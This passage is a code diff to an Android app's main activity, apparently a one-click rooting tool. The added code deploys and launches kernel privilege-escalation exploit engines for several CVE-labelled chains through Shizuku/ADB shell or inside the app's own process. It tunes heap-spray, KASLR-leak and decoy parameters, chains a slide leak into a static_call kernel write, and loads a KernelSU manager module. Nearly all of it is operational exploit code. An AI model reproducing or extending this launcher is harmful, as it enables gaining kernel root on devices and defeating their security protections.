         Option opt = options.get(selectedOption);
+        if (runBtn != null) {
+            runBtn.setText("cve98432".equals(opt.kind) ? "开始 98432 测试" : "一键提权");
+        }
         exploitHint.setText(opt.available
                 ? "当前选择：" + opt.title + " · " + opt.desc
                 : "当前选择：" + opt.title + " 暂无当前内核 profile，请切换另一项");
@@ -2298,6 +2867,7 @@ public class MainActivity extends Activity {
                 + "export CVE99491_KSU_MANAGER='" + managerPkg + "'\n"
                 + "export CVE99491_SPRAY_UDP=1\n"
                 + "export CVE99491_KEEP_PERMISSIVE=1\n"
+                + "export ALLOW_SHELL='" + (prefs.getBoolean("allow_shell", true) ? "--allow-shell" : "") + "'\n"
                 + "export CVE99491_SHELL_CMD=\"OUT=" + work
                 + "/late-load.txt sh " + work + "/late-load.sh\"\n"
                 + "./tool --mode=real_cred --force-fire --spray 4096"
@@ -2359,7 +2929,9 @@ public class MainActivity extends Activity {
         String nativeDir = getApplicationInfo().nativeLibraryDir;
         File dir = new File(getExternalFilesDir(null), "cve143204");
         if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
-        File exe = copyAsset("uar_op15", new File(dir, "uar"));
+        boolean is54254 = profileAsset.contains("pfum10");
+        File exe = copyAsset(is54254 ? "uar_pfum10" : "uar_op15",
+                new File(dir, "uar"));
         File prof = copyAsset(profileAsset, new File(dir, "profile.json"));
         String work = "/data/local/tmp/cve143204";
         String logPath = "/data/local/tmp/cve143204.log";
@@ -2378,16 +2950,36 @@ public class MainActivity extends Activity {
                     + "' /data/local/tmp/ksyms_raw.txt");
             preps.add("chmod 644 /data/local/tmp/ksyms_raw.txt");
         }
+        if (is54254) {
+            File ksyms = copyAsset("ksyms_raw_pfum10.txt",
+                    new File(dir, "ksyms_raw.txt"));
+            preps.add("cp '" + ksyms.getAbsolutePath()
+                    + "' /data/local/tmp/ksyms_raw.txt");
+            preps.add("chmod 644 /data/local/tmp/ksyms_raw.txt");
+        }
         for (String pc : preps) {
-            String out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+            String out = "";
+            /* 无线 ADB 偶发 Connection reset：重试（exec 内部会 mDNS 重新
+             * 找端口），不要一次 reset 就把整条链判死。 */
+            for (int attempt = 0; attempt < 4; attempt++) {
+                out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+                if (!out.contains("__ERR__") && out.contains("__EXIT__0")) break;
+                if (attempt < 3) Thread.sleep(800);
+            }
             if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
                 throw new Exception("143204 部署失败: " + out.trim());
         }
-        String env = "UAR_MANAGER='" + managerPkg + "' CVE143204_PROFILE='" + work + "/profile.json'";
+        String env = "UAR_MANAGER='" + managerPkg + "' UAR_UNLOAD_GUARD=1"
+                + " CVE143204_PROFILE='" + work + "/profile.json'";
         String bg = "( " + env + " setsid '" + work + "/uar' --profile '" + work + "/profile.json'"
                 + " </dev/null > " + logPath + " 2>&1;"
                 + " echo UAR_RC=$? >> " + logPath + " ) & sleep 1; echo UAR_STARTED";
-        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg}, baseEnv, "/");
+        String launch = "";
+        for (int attempt = 0; attempt < 4; attempt++) {
+            launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg}, baseEnv, "/");
+            if (launch.contains("UAR_STARTED")) break;
+            if (attempt < 3) Thread.sleep(800);
+        }
         append("[*] 启动 143204: " + launch.trim());
         if (!launch.contains("UAR_STARTED"))
             throw new Exception("143204 启动失败: " + launch.trim());
@@ -2404,12 +2996,166 @@ public class MainActivity extends Activity {
         return last;
     }
 
-    /** CVE-2026-143204, 6.18.21 UMH chain (profile driven). */
+    /** CVE-2026-143204, 6.18.21 UMH chain (profile driven).
+     *  Runs in the app's own uid (untrusted_app) straight from the native
+     *  library dir: the 6.18 chain was verified in app context, and the
+     *  engine needs neither Shizuku nor a shell.  The old Shizuku path is
+     *  kept only as a fallback when the native copy cannot be executed. */
     private String runUar61821(String[] baseEnv, String profileAsset) throws Exception {
+        File work = new File(getFilesDir(), "uar61821");
+        if (!work.exists() && !work.mkdirs()) throw new Exception("mkdir " + work);
+        File prof = copyAsset(profileAsset, new File(work, "profile.json"));
+        String libDir = getApplicationInfo().nativeLibraryDir;
+        File exe = new File(libDir, "libuar61821.so");
+        File helper = new File(libDir, prefs.getBoolean("allow_shell", true)
+                ? "libumh_helper.so" : "libumh_helper_noas.so");
+        if (exe.isFile() && helper.isFile()) {
+            try {
+                return runUar61821InApp(exe, helper, prof, work);
+            } catch (Throwable t) {
+                append("[!] 应用内执行失败，回退 Shizuku: " + t);
+            }
+        }
+        return runUar61821ViaShell(baseEnv, profileAsset);
+    }
+
+    private String runUar61821InApp(File exe, File helper, File prof, File work)
+            throws Exception {
+        final File marker = new File(work, "ksu_marker.txt");
+        final File logFile = new File(work, "run.log");
+        try { marker.delete(); } catch (Throwable ignored) {}
+
+        ProcessBuilder pb = new ProcessBuilder(
+                exe.getAbsolutePath(),
+                "--profile", prof.getAbsolutePath(),
+                "--helper", helper.getAbsolutePath(),
+                "--marker", marker.getAbsolutePath());
+        java.util.Map<String, String> env = pb.environment();
+        env.put("PATH", "/system/bin:/system/xbin");
+        env.put("HOME", "/");
+        env.put("UAR_MANAGER", managerPkg);
+        env.put("UAR_KSU_PKG", managerPkg);
+        env.put("GATE_ATTEMPTS", "8");
+        env.put("LEAK_ATTEMPTS", "32");
+        env.put("UAR_UNLOAD_GUARD", "1");
+        env.put("CVE143204_PROFILE", prof.getAbsolutePath());
+        /* app 进程带 zygote 的 seccomp 过滤：rseq(293) 不在 bionic 白名单里，
+         * 静态 glibc 一进 main 就调它会被 TRAP 成 SIGSYS(159)。关掉 rseq。 */
+        env.put("GLIBC_TUNABLES", "glibc.pthread.rseq=0");
+        env.put("ALLOW_SHELL", prefs.getBoolean("allow_shell", true) ? "--allow-shell" : "");
+        /* decoy 风暴：6144 对里只要有 1 对没看到 OOO 就判 incomplete 直接
+         * 放弃 victim。放宽等待时间与重发轮次（引擎里 DECOY_RETRY 会重发 B
+         * 到缺失的对上）。 */
+        env.put("DECOY_WAIT_MS", "60000");
+        env.put("DECOY_RETRY_ROUNDS", "8");
+        pb.redirectErrorStream(true);
+
+        append("[*] 143204 引擎：应用内直接执行（无需 Shizuku/shell）");
+        append("[*] 引擎: " + exe.getAbsolutePath() + " (" + exe.length() + "B, exec="
+                + exe.canExecute() + "), profile=" + prof.getAbsolutePath());
+        /* 自检：只加载 profile 就退出，用来确认 app 上下文能 exec 引擎。 */
+        try {
+            String chk = runCapture(new String[]{exe.getAbsolutePath(),
+                    "--profile", prof.getAbsolutePath(), "--check"}, 8000);
+            append("[*] 引擎自检: " + (chk.trim().isEmpty() ? "(无输出)" : chk.trim()));
+        } catch (Throwable t) {
+            append("[!] 引擎自检失败: " + t);
+        }
+        final long t0 = System.currentTimeMillis();
+        final Process p = pb.start();
+        final StringBuilder sb = new StringBuilder();
+        final java.io.FileOutputStream fos = new java.io.FileOutputStream(logFile);
+        Thread rd = new Thread(new Runnable() {
+            @Override public void run() {
+                try {
+                    java.io.BufferedReader br = new java.io.BufferedReader(
+                            new java.io.InputStreamReader(p.getInputStream()), 8192);
+                    String line;
+                    while ((line = br.readLine()) != null) {
+                        synchronized (sb) {
+                            sb.append(line).append('\n');
+                            if (sb.length() > 400000) sb.delete(0, 200000);
+                        }
+                        try { fos.write((line + "\n").getBytes("UTF-8")); }
+                        catch (Throwable ignored) {}
+                    }
+                } catch (Throwable ignored) {}
+                try { fos.close(); } catch (Throwable ignored) {}
+            }
+        });
+        rd.setDaemon(true);
+        rd.start();
+
+        String tail = "";
+        for (int i = 0; i < 420; i++) {
+            Thread.sleep(2000);
+            synchronized (sb) { tail = sb.toString(); }
+            if (tail.contains("UAR_RC=") || tail.contains("PAUSE_RETAIN")
+                    || tail.contains("KEEPER_UNAVAILABLE")
+                    || tail.contains("PROFILE_LOAD_FAILED")
+                    || tail.contains("PROFILE_RUNTIME_FAILED")
+                    || tail.contains("UMH_HELPER_DONE")
+                    || tail.contains("UAR_DONE_EXIT")) break;
+            boolean alive = true;
+            try { p.exitValue(); alive = false; }
+            catch (IllegalThreadStateException e) { alive = true; }
+            if (!alive) {
+                Thread.sleep(500);
+                synchronized (sb) { tail = sb.toString(); }
+                break;
+            }
+        }
+        int rc = -1;
+        boolean ended = false;
+        try { rc = p.exitValue(); ended = true; } catch (Throwable ignored) {}
+        long ms = System.currentTimeMillis() - t0;
+        append("[*] 143204 引擎: 输出 " + tail.length() + " 字节，用时 " + (ms / 1000)
+                + "s，退出码=" + (ended ? String.valueOf(rc) : "仍在运行"));
+        if (tail.trim().isEmpty())
+            append("[!] 引擎无任何输出 —— 可能是 exec 被拒/进程被信号杀死，见上方自检结果");
+        return tail;
+    }
+
+    /** 同步跑一个短命令，返回合并后的 stdout+stderr（带超时）。 */
+    private String runCapture(String[] argv, long timeoutMs) throws Exception {
+        ProcessBuilder pb = new ProcessBuilder(argv);
+        pb.environment().put("GLIBC_TUNABLES", "glibc.pthread.rseq=0");
+        pb.redirectErrorStream(true);
+        final Process p = pb.start();
+        final StringBuilder sb = new StringBuilder();
+        Thread rd = new Thread(new Runnable() {
+            @Override public void run() {
+                try {
+                    java.io.BufferedReader br = new java.io.BufferedReader(
+                            new java.io.InputStreamReader(p.getInputStream()));
+                    String line;
+                    while ((line = br.readLine()) != null) sb.append(line).append('\n');
+                } catch (Throwable ignored) {}
+            }
+        });
+        rd.setDaemon(true);
+        rd.start();
+        long end = System.currentTimeMillis() + timeoutMs;
+        while (System.currentTimeMillis() < end) {
+            try { p.exitValue(); break; } catch (Throwable ignored) {}
+            Thread.sleep(100);
+        }
+        try { p.destroy(); } catch (Throwable ignored) {}
+        rd.join(1000);
+        String out = sb.toString();
+        if (out.trim().isEmpty()) {
+            try { out = out + "exit=" + p.exitValue(); } catch (Throwable ignored) {}
+        }
+        return out;
+    }
+
+    private String runUar61821ViaShell(String[] baseEnv, String profileAsset) throws Exception {
         File dir = new File(getExternalFilesDir(null), "cve143204_61821");
         if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
         File exe = copyAsset("uar61821", new File(dir, "uar61821"));
-        File helper = copyAsset("umh_ksu_helper", new File(dir, "umh_ksu_helper"));
+        File helper = copyAsset(prefs.getBoolean("allow_shell", true)
+                ? "umh_ksu_helper" : "umh_ksu_helper_noas",
+                new File(dir, "umh_ksu_helper"));
         File prof = copyAsset(profileAsset, new File(dir, "profile.json"));
         String work = "/data/local/tmp/cve143204_61821";
         String logPath = "/data/local/tmp/cve143204_61821.log";
@@ -2426,7 +3172,9 @@ public class MainActivity extends Activity {
                 throw new Exception("143204-61821 部署失败: " + out.trim());
         }
         String env = "UAR_MANAGER='" + managerPkg + "' UAR_KSU_PKG='" + managerPkg + "'"
-                + " GATE_ATTEMPTS=8"
+                + " GATE_ATTEMPTS=8 LEAK_ATTEMPTS=32"
+                + " UAR_UNLOAD_GUARD=1"
+                + " ALLOW_SHELL='" + (prefs.getBoolean("allow_shell", true) ? "--allow-shell" : "") + "'"
                 + " CVE143204_PROFILE='" + work + "/profile.json'";
         String bg = "( " + env + " setsid '" + work + "/uar61821'"
                 + " --profile '" + work + "/profile.json'"
@@ -2454,11 +3202,13 @@ public class MainActivity extends Activity {
         return last;
     }
 
-    private String runGhostlock(String[] baseEnv) throws Exception {
+    private String runGhostlock(String[] baseEnv, Option opt) throws Exception {
         String nativeDir = getApplicationInfo().nativeLibraryDir;
         File dir = new File(getExternalFilesDir(null), "ghostlock49");
         if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
-        File profile = copyAsset("profile_pcam00_4.9.227.priv1",
+        String profileAsset = (opt != null && opt.arg != null && !opt.arg.isEmpty())
+                ? opt.arg : "profile_pcam00_4.9.227.priv1";
+        File profile = copyAsset(profileAsset,
                 new File(dir, "profile.priv1"));
         String work = "/data/local/tmp/ghostlock49";
         String logPath = "/data/local/tmp/ghostlock49.log";
@@ -2476,18 +3226,20 @@ public class MainActivity extends Activity {
         for (String pc : preps) {
             String out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
             if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
-                throw new Exception("GhostLock 4.9 部署失败: " + out.trim());
+                throw new Exception("GhostLock 部署失败: " + out.trim());
         }
         String env = "LSPRIVILEGE_HOME='" + work + "' LSPRIVILEGE_KSU_LOG='" + ksuLog + "'";
         if (!ksud.isEmpty()) env += " LSPRIVILEGE_KSUD='" + ksud + "'";
+        String extra = (opt != null && "test".equals(opt.payload)) ? " --force-attack" : "";
         String bg = "( " + env + " setsid '" + nativeDir + "/libghostlock49.so'"
                 + " --load-prebuilt-profile '" + work + "/profile.priv1'"
+                + extra
                 + " </dev/null > " + logPath + " 2>&1;"
                 + " echo GHOSTLOCK49_RC=$? >> " + logPath + " ) & sleep 1; echo GHOSTLOCK49_STARTED";
         String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg}, baseEnv, "/");
-        append("[*] 启动 GhostLock 4.9: " + launch.trim());
+        append("[*] 启动 GhostLock: " + launch.trim());
         if (!launch.contains("GHOSTLOCK49_STARTED"))
-            throw new Exception("GhostLock 4.9 启动失败: " + launch.trim());
+            throw new Exception("GhostLock 启动失败: " + launch.trim());
         String last = "";
         for (int i = 0; i < 180; i++) {
             Thread.sleep(2000);
@@ -2495,6 +3247,224 @@ public class MainActivity extends Activity {
                     "tail -n 240 " + logPath + " 2>/dev/null"}, baseEnv, "/");
             if (!tail.contains("__ERR__") && !tail.trim().isEmpty()) last = tail;
             if (tail.contains("GHOSTLOCK49_RC=")) break;
+        }
+        return last;
+    }
+
+    /**
+     * 5.15.197 的 CVE-2026-99235 链：tracefs hist UAF -> static_call 8 字节写。
+     * 引擎、profile 和管理器 LKM 由 App 推送到 /data/local/tmp/x99235。
+     */
+    private String runCve99235_515(String[] baseEnv, Option opt) throws Exception {
+        String work = "/data/local/tmp/x99235";
+        File dir = new File(getExternalFilesDir(null), "cve99235_515");
+        if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
+        File engine = copyAsset(opt.lib, new File(dir, "ek99235-spin"));
+        File profile = copyAsset(opt.arg, new File(dir, "ek99235.profile"));
+        File ko = copyAsset(opt.payload, new File(dir, "mgr.ko"));
+
+        String ksudSrc = "";
+        try {
+            String libDir = getPackageManager()
+                    .getApplicationInfo(managerPkg, 0).nativeLibraryDir;
+            for (String n : new String[]{"libksud.so", "librgslxhhgys.so"}) {
+                File f = new File(libDir, n);
+                if (f.isFile()) { ksudSrc = f.getAbsolutePath(); break; }
+            }
+        } catch (Throwable ignored) {}
+
+        List<String> preps = new ArrayList<String>();
+        preps.add("mkdir -p " + work);
+        preps.add("cp '" + engine.getAbsolutePath() + "' " + work + "/ek99235-spin");
+        preps.add("cp '" + profile.getAbsolutePath() + "' " + work + "/ek99235.profile");
+        preps.add("cp '" + ko.getAbsolutePath() + "' " + work + "/mgr.ko");
+        preps.add("chmod 755 " + work + "/ek99235-spin");
+        preps.add("chmod 644 " + work + "/ek99235.profile " + work + "/mgr.ko");
+        if (!ksudSrc.isEmpty())
+            preps.add("cp '" + ksudSrc + "' " + work + "/ksud-mgr");
+        for (String pc : preps) {
+            String out = "";
+            for (int attempt = 0; attempt < 3; attempt++) {
+                if (attempt > 0) Thread.sleep(500);
+                out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+                if (!out.contains("Command cancelled by user")) break;
+            }
+            if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
+                throw new Exception("99235 部署失败: " + out.trim());
+        }
+
+        String env = "PATH=/system/bin:/system/xbin:/data/adb/ksu/bin HOME=/ "
+                + "EK_FAST=1 EK_TIMING=1 EK_KO=" + work + "/mgr.ko "
+                + "EK_MGR='" + managerPkg + "' "
+                + (ksudSrc.isEmpty() ? "" : "EK_KSUD_SRC=" + work + "/ksud-mgr ")
+                + "EK_SCHEME='cve-2026-99235' EK_PROFILE=" + work + "/ek99235.profile "
+                + "EK_RUNTIME=" + work + "/ek99235.runtime "
+                + "EK_EVENTS=" + work + "/events.log";
+        String mkCmd = "cd " + work + " && rm -f run.log mk.log started ek99235.runtime events.log; "
+                + env + " timeout 180 ./ek99235-spin mkprofile auto > mk.log 2>&1; "
+                + "echo MK_RC=$? >> mk.log";
+        String mkOut = Shz.exec(new String[]{"/system/bin/sh", "-c", mkCmd}, baseEnv, "/");
+        append(mkOut);
+        String mkLog = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                "tail -n 80 " + work + "/mk.log"}, baseEnv, "/");
+        append(mkLog);
+        if (!mkLog.contains("MK_RC=0")) {
+            append("[-] 99235 mkprofile 失败");
+            return mkLog;
+        }
+
+        String runCmd = "cd " + work + " && " + env
+                + " setsid ./ek99235-spin run > run.log 2>&1 < /dev/null & "
+                + "echo CVE99235_STARTED";
+        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", runCmd}, baseEnv, "/");
+        append("[*] 启动 5.15 99235: " + launch.trim());
+        if (!launch.contains("CVE99235_STARTED"))
+            throw new Exception("99235 启动失败: " + launch.trim());
+
+        String last = "";
+        for (int i = 0; i < 120; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 160 " + work + "/run.log 2>/dev/null"}, baseEnv, "/");
+            if (!tail.contains("__ERR__") && !tail.trim().isEmpty()) last = tail;
+            if (tail.contains("@@EV verify done")
+                    || tail.contains("ksu: done uid=")
+                    || tail.contains("ABORT")
+                    || tail.contains("failed")
+                    || tail.contains("FAIL")
+                    || tail.contains("ERROR")) break;
+        }
+        boolean ok = last.contains("@@EV verify done") || last.contains("ksu: done uid=");
+        if (!ok) {
+            Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "pkill -f '/data/local/tmp/x99235/ek99235-spin' || true"}, baseEnv, "/");
+        }
+        return last;
+    }
+
+    /**
+     * 6.18.21 实验链：先用 99491 引擎的 anchor-only 阶段泄漏 KASLR slide，
+     * 再把 slide 交给 99235 引擎完成 8 字节 static_call 写和管理器 late-load。
+     * 每个 6.18.21 build 使用各自编译的 99235 引擎和 guard_cleanup.ko。
+     */
+    private String runCve99235(String[] baseEnv, Option opt) throws Exception {
+        String nativeDir = getApplicationInfo().nativeLibraryDir;
+        File src = new File(nativeDir, opt.lib);
+        if (!src.isFile()) throw new Exception("缺少 " + opt.lib);
+        String work = "/data/local/tmp/cve99235";
+        String logPath = work + "/99235.log";
+
+        /* 引擎的 resolve_ksud() 只对 SukiSU (com.sukisu.ultra) 调 pm path；
+         * 选中其它管理器（如 me.weishu.kernelsu）会 "pm path failed"。
+         * 直接用 CVE99235_KSUD 指定管理器的 ksud 库，绕过 pm path。 */
+        String ksudMgr = "";
+        try {
+            String libDir = getPackageManager()
+                    .getApplicationInfo(managerPkg, 0).nativeLibraryDir;
+            for (String n : new String[]{"libksud.so", "librgslxhhgys.so"}) {
+                File f = new File(libDir, n);
+                if (f.isFile()) { ksudMgr = f.getAbsolutePath(); break; }
+            }
+        } catch (Throwable ignored) {}
+
+        List<String> preps = new ArrayList<String>();
+        preps.add("mkdir -p " + work);
+        preps.add("cp '" + src.getAbsolutePath() + "' " + work + "/cve99235");
+        preps.add("chmod 755 " + work + "/cve99235");
+        if (!ksudMgr.isEmpty()) {
+            preps.add("cp '" + ksudMgr + "' " + work + "/ksud-mgr");
+            preps.add("chmod 755 " + work + "/ksud-mgr");
+        }
+        for (String pc : preps) {
+            String out = "";
+            for (int attempt = 0; attempt < 3; attempt++) {
+                if (attempt > 0) Thread.sleep(500);
+                out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+                if (!out.contains("Command cancelled by user")) break;
+            }
+            if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
+                throw new Exception("99235 部署失败: " + out.trim());
+        }
+
+        String slide = null;
+        try {
+            List<String> leakEnv = new ArrayList<String>();
+            leakEnv.add("PATH=/system/bin:/system/xbin:/data/adb/ksu/bin");
+            leakEnv.add("HOME=/");
+            leakEnv.add("CVE99491_ANCHOR_ONLY=1");
+            leakEnv.add("CVE99491_WORKDIR=/data/local/tmp/cve99491");
+            if (opt.payload != null && opt.payload.length() > 0) {
+                File prof = new File(getExternalFilesDir(null), opt.payload);
+                copyAsset(opt.payload, prof);
+                String prep = "mkdir -p /data/local/tmp/cve99491 && cp '"
+                        + prof.getAbsolutePath()
+                        + "' /data/local/tmp/cve99491/profile.json && "
+                        + "chmod 644 /data/local/tmp/cve99491/profile.json";
+                String po = Shz.exec(new String[]{"/system/bin/sh", "-c", prep},
+                        baseEnv, "/");
+                if (po.contains("__ERR__") || !po.contains("__EXIT__0"))
+                    append("[!] 部署 99491 profile 失败: " + po.trim());
+                else {
+                    leakEnv.add("CVE99491_PROFILE=/data/local/tmp/cve99491/profile.json");
+                    append("[*] 已部署 99491 profile: " + opt.payload);
+                }
+            }
+            String leakLib = (opt.arg != null && opt.arg.length() > 0)
+                    ? opt.arg : "libk61821r.so";
+            String leakCmd = "cd /data/local/tmp && timeout 180 '"
+                    + nativeDir + "/" + leakLib + "' --mode=real_cred";
+            String leakOut = Shz.exec(new String[]{"/system/bin/sh", "-c", leakCmd},
+                    leakEnv.toArray(new String[0]), "/");
+            append(leakOut);
+            Matcher m = Pattern.compile("(?i)(?:kaslr\\s+)?slide=(0x[0-9a-f]+)").matcher(leakOut);
+            while (m.find()) slide = m.group(1);
+        } catch (Throwable t) {
+            append("[!] 99491 slide 泄漏阶段异常: " + t);
+        }
+        if (slide != null) append("[*] 99491 slide=" + slide);
+        else append("[!] 99491 未产出 slide，回退 99235 自带 KASLR leak");
+
+        List<String> env = new ArrayList<String>();
+        env.add("PATH=/system/bin:/system/xbin:/data/adb/ksu/bin");
+        env.add("HOME=/");
+        env.add("CVE99235_MANAGER_PKG=" + managerPkg);
+        env.add("CVE99235_KMI=android17-6.18");
+        env.add("CVE99235_TIMING=1");
+        if (!ksudMgr.isEmpty()) env.add("CVE99235_KSUD=" + work + "/ksud-mgr");
+        StringBuilder run = new StringBuilder();
+        /* 99491 阶段在 tracefs 里留下的开关/大缓冲会让 99235 的整段 trace
+         * 读完变慢；启动前复位 tracing_on、清空 trace、把缓冲缩回默认值。 */
+        run.append("echo 0 > /sys/kernel/tracing/tracing_on 2>/dev/null; ")
+           .append("echo > /sys/kernel/tracing/trace 2>/dev/null; ")
+           .append("echo 1409 > /sys/kernel/tracing/buffer_size_kb 2>/dev/null; ");
+        run.append("cd ").append(work).append(" && ");
+        run.append("setsid '").append(work).append("/cve99235' --all");
+        if (slide != null) run.append(" ").append(slide);
+        run.append(" </dev/null > ").append(logPath)
+                .append(" 2>&1 & sleep 1; echo CVE99235_STARTED");
+        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", run.toString()},
+                env.toArray(new String[0]), "/");
+        append("[*] 启动 99235: " + launch.trim());
+        if (!launch.contains("CVE99235_STARTED"))
+            throw new Exception("99235 启动失败: " + launch.trim());
+
+        String last = "";
+        for (int i = 0; i < 330; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 200 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            if (!tail.contains("__ERR__") && !tail.trim().isEmpty()) last = tail;
+            if (tail.contains("all-in-one done")
+                    || tail.contains("kernelsu_live=true")
+                    || tail.contains("LATE_LOAD_RC=exit status: 0")
+                    || tail.contains("parking")
+                    || tail.contains("FAILED")
+                    || tail.contains("REFUSE")
+                    || tail.contains("SLIDE LEAK FAILED")) break;
+        }
+        if (last.contains("parking") || last.contains("FAILED") || last.contains("REFUSE")) {
+            Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "pkill -f '/data/local/tmp/cve99235/cve99235' || true"}, baseEnv, "/");
         }
         return last;
     }
@@ -2516,9 +3486,17 @@ public class MainActivity extends Activity {
                     + "/data/local/tmp/ksud 2>/dev/null"}, baseEnv, "/");
             if (out.contains("__EXIT__0")) break;
         }
+        /* 6.6 分支（RMX3687 / Pad3 / PKB110 6.6.30）用单独编的 66 版库，
+         * 与 6.18 分支的 libtimer98260.so 保持独立代码。 */
+        String tlib = "libtimer98260.so";
+        if (release.contains("g3b30dff93dd7")
+                || release.contains("g80a775ace889")
+                || release.contains("gc6f5283046c6")) {
+            tlib = "libtimer98260_66.so";
+        }
         String cmd = "rm -f " + logPath + "; cd " + nativeDir
                 + " && MGR_PKG=" + managerPkg
-                + " setsid ./libtimer98260.so fake </dev/null > " + logPath
+                + " setsid ./" + tlib + " fake </dev/null > " + logPath
                 + " 2>&1 & sleep 1; echo TIMER_STARTED";
         String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
         StringBuilder sb = new StringBuilder(out);
@@ -2543,6 +3521,11 @@ public class MainActivity extends Activity {
                     || tail.contains("parking without reap")
                     || tail.contains("stage selinux failed")
                     || tail.contains("stage fake_cred failed")
+                    || tail.contains("trigger never ready")
+                    || tail.contains("exec tid not received")
+                    || tail.contains("timer site slide not page aligned")
+                    || tail.contains("victim not captured")
+                    || tail.contains("bad base=")
                     || tail.contains("not supported");
             if (done) {
                 sb.append(tail);
@@ -3432,6 +4415,81 @@ public class MainActivity extends Activity {
      * Dumps every chain log to a user-visible file.  The on-screen console only
      * keeps the tail, so this is the way to hand over a complete run.
      */
+    /** /data/local/tmp/... 路径 → App 私有目录下的快照文件名。 */
+    private static String snapshotName(String path) {
+        String p = path;
+        String prefix = "/data/local/tmp/";
+
+        if (p.startsWith(prefix)) p = p.substring(prefix.length());
+        return p.replace('/', '_');
+    }
+
+    private String readRunLogSnapshot(String path) {
+        try {
+            File f = new File(new File(getFilesDir(), "tmp-logs"), snapshotName(path));
+
+            if (!f.exists()) return null;
+            FileInputStream fis = new FileInputStream(f);
+            byte[] buf = new byte[(int) f.length()];
+            int n = 0;
+
+            while (n < buf.length) {
+                int r = fis.read(buf, n, buf.length - n);
+
+                if (r <= 0) break;
+                n += r;
+            }
+            fis.close();
+            return new String(buf, 0, n, "UTF-8");
+        } catch (Throwable t) {
+            return null;
+        }
+    }
+
+    /**
+     * 把 /data/local/tmp 下的运行日志复制到 App 私有目录。Shizuku / 无线 ADB
+     * 一旦可用就调用：重启或断开后 /data/local/tmp 就读不到了，有了快照，
+     * 之后任何时候点「导出日志」都能带上这些日志。
+     */
+    private void snapshotRunLogs() {
+        if (!Shz.ready()) return;
+        final String[] env = {"PATH=/system/bin:/system/xbin", "HOME=/"};
+        final String cmd = "for f in " + java.util.Arrays.toString(RUN_LOG_FILES)
+                .replace("[", "").replace("]", "").replace(", ", " ")
+                + "; do echo \"@@FILE $f\"; cat \"$f\" 2>/dev/null || echo '(missing)'; done";
+        new Thread(new Runnable() {
+            @Override public void run() {
+                try {
+                    String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd},
+                            env, "/");
+
+                    if (out == null || out.contains("__ERR__")) return;
+                    File dir = new File(getFilesDir(), "tmp-logs");
+
+                    if (!dir.exists() && !dir.mkdirs()) return;
+                    String[] parts = out.split("@@FILE ", -1);
+
+                    for (int i = 1; i < parts.length; i++) {
+                        String part = parts[i];
+                        int nl = part.indexOf('\n');
+
+                        if (nl <= 0) continue;
+                        String path = part.substring(0, nl).trim();
+                        String body = part.substring(nl + 1);
+
+                        if (body.endsWith("\n")) body = body.substring(0, body.length() - 1);
+                        if (body.equals("(missing)")) continue;
+                        File dst = new File(dir, snapshotName(path));
+                        FileOutputStream fos = new FileOutputStream(dst);
+
+                        fos.write(body.getBytes("UTF-8"));
+                        fos.close();
+                    }
+                } catch (Throwable ignored) {}
+            }
+        }).start();
+    }
+
     private void exportRunLogs() {
         append("[log] 正在收集完整日志…");
         new Thread(new Runnable() {
@@ -3460,37 +4518,76 @@ public class MainActivity extends Activity {
                 sb.append("display=").append(Build.DISPLAY).append('\n');
                 sb.append("incremental=").append(Build.VERSION.INCREMENTAL).append('\n');
                 sb.append("fingerprint=").append(Build.FINGERPRINT).append("\n\n");
-                String[] files = {
-                        "/data/local/tmp/timer98260.log",
-                        "/data/local/tmp/cve99491_findn5/tool.log",
-                        "/data/local/tmp/cve99491_findn5/late-load.txt",
-                        "/data/local/tmp/cve99491/tool.log",
-                        "/data/local/tmp/cve99491/exp.log",
-                        "/data/local/tmp/cve99491/exp2.log",
-                        "/data/local/tmp/shark_ic.log",
-                        "/data/local/tmp/shark_last.log",
-                        "/data/local/tmp/ghostlock49.log",
-                        "/data/local/tmp/ghostlock49_ksu.log",
-                        "/data/local/tmp/cve143204.log",
-                        "/data/local/tmp/cve99491_run.log",
-                        "/data/local/tmp/cve143204_61821.log",
-                };
-                for (String f : files) {
-                    sb.append("===== ").append(f).append(" =====\n");
-                    String out;
-                    try {
-                        if (!Shz.ready()) {
-                            out = "(Shizuku 未运行，跳过 /data/local/tmp 日志读取)";
-                        } else {
-                            out = Shz.exec(new String[]{"/system/bin/sh", "-c",
-                                    "cat " + f + " 2>&1 || echo '(missing)'"},
-                                    new String[]{"PATH=/system/bin:/system/xbin", "HOME=/"}, "/");
+                /* 一次性取回 /data/local/tmp 日志 + dmesg + pstore。
+                 * 无线 ADB 每调一次 Shz.exec 都要重连一次（0.5–3 s），原来按
+                 * 文件逐个 cat：13 个文件 + dmesg + pstore = 15 次连接 → 导出
+                 * 动辄几十秒，而且 AdbClient 的 socket 读超时被设成 0，连接
+                 * 一卡住这个线程就永远不回。现在合并成 1 次，并且用 25 s
+                 * 的看门狗，超时就退回自动快照。 */
+                java.util.Map<String, String> dump = new java.util.HashMap<String, String>();
+                boolean live = false;
+
